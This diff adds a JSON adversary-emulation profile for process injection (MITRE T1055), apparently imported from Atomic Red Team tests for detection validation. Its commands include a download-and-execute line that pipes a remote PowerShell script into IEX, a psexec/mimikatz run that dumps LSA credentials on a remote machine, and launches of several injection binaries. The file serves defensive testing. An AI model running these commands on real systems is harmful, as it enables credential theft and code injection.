@@ -1,0 +1,131 @@
+{
+  "profile_id": "profile_t1055",
+  "name": "T1055: Process Injection",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1055.",
+  "technique_ids": [
+    "T1055"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Shellcode execution via VBA",
+      "auto_generated_guid": "1c91e740-1729-4329-b779-feba6e71d048",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing)\nInvoke-Maldoc -macroFile \"#{txt_path}\" -officeProduct \"Word\" -sub \"Execute\"\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Remote Process Injection in LSASS via mimikatz",
+      "auto_generated_guid": "3203ad24-168e-4bec-be36-f79b13ef8a83",
+      "executor": "command_prompt",
+      "command": "\"#{psexec_path}\" /accepteula \\\\#{machine} -c #{mimikatz_path} \"lsadump::lsa /inject /id:500\" \"exit\"\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Section View Injection",
+      "auto_generated_guid": "c6952f41-6cf0-450a-b352-2ca8dae7c178",
+      "executor": "powershell",
+      "command": "$notepad = Start-Process notepad -passthru\nStart-Process \"$PathToAtomicsFolder\\T1055\\bin\\x64\\InjectView.exe\"\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Dirty Vanity process Injection",
+      "auto_generated_guid": "49543237-25db-497b-90df-d0a0a6e8fe2c",
+      "executor": "powershell",
+      "command": "Start-Process \"$PathToAtomicsFolder\\T1055\\bin\\x64\\redVanity.exe\" #{pid}\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Read-Write-Execute process Injection",
+      "auto_generated_guid": "0128e48e-8c1a-433a-a11a-a5387384f1e1",
+      "executor": "powershell",
+      "command": "$address = (& \"$PathToAtomicsFolder\\T1055\\bin\\x64\\searchVuln.exe\" \"$PathToAtomicsFolder\\T1055\\bin\\x64\\vuln_dll\\\" | Out-String | Select-String -Pattern \"VirtualAddress: (\\w+)\").Matches.Groups[1].Value\n& \"PathToAtomicsFolder\\T1055\\bin\\x64\\RWXinjectionLocal.exe\" \"#{vuln_dll}\" $address\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Process Injection with Go using UuidFromStringA WinAPI",
+      "auto_generated_guid": "2315ce15-38b6-46ac-a3eb-5e21abef2545",
+      "executor": "powershell",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\UuidFromStringA.exe -debug\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Process Injection with Go using EtwpCreateEtwThread WinAPI",
+      "auto_generated_guid": "7362ecef-6461-402e-8716-7410e1566400",
+      "executor": "powershell",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\EtwpCreateEtwThread.exe -debug\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Remote Process Injection with Go using RtlCreateUserThread WinAPI",
+      "auto_generated_guid": "a0c1725f-abcd-40d6-baac-020f3cf94ecd",
+      "executor": "powershell",
+      "command": "$process = Start-Process #{spawn_process_path} -passthru\n$PathToAtomicsFolder\\T1055\\bin\\x64\\RtlCreateUserThread.exe -pid $process.Id -debug\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Remote Process Injection with Go using CreateRemoteThread WinAPI",
+      "auto_generated_guid": "69534efc-d5f5-4550-89e6-12c6457b9edd",
+      "executor": "powershell",
+      "command": "$process = Start-Process #{spawn_process_path} -passthru\n$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateRemoteThread.exe -pid $process.Id -debug\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Remote Process Injection with Go using CreateRemoteThread WinAPI (Natively)",
+      "auto_generated_guid": "2a4ab5c1-97ad-4d6d-b5d3-13f3a6c94e39",
+      "executor": "powershell",
+      "command": "$process = Start-Process #{spawn_process_path} -passthru\n$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateRemoteThreadNative.exe -pid $process.Id -debug\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Process Injection with Go using CreateThread WinAPI",
+      "auto_generated_guid": "2871ed59-3837-4a52-9107-99500ebc87cb",
+      "executor": "powershell",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateThread.exe -debug\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "Process Injection with Go using CreateThread WinAPI (Natively)",
+      "auto_generated_guid": "2a3c7035-d14f-467a-af94-933e49fe6786",
+      "executor": "powershell",
+      "command": "$PathToAtomicsFolder\\T1055\\bin\\x64\\CreateThreadNative.exe -debug\n"
+    },
+    {
+      "technique_id": "T1055",
+      "technique_name": "Process Injection",
+      "name": "UUID custom process Injection",
+      "auto_generated_guid": "0128e48e-8c1a-433a-a11a-a5304734f1e1",
+      "executor": "powershell",
+      "command": "Start-Process \"#{exe_binary}\"\nStart-Sleep -Seconds 7\nGet-Process -Name Notepad -ErrorAction SilentlyContinue | Stop-Process -Force"
+    }
+  ]
+}
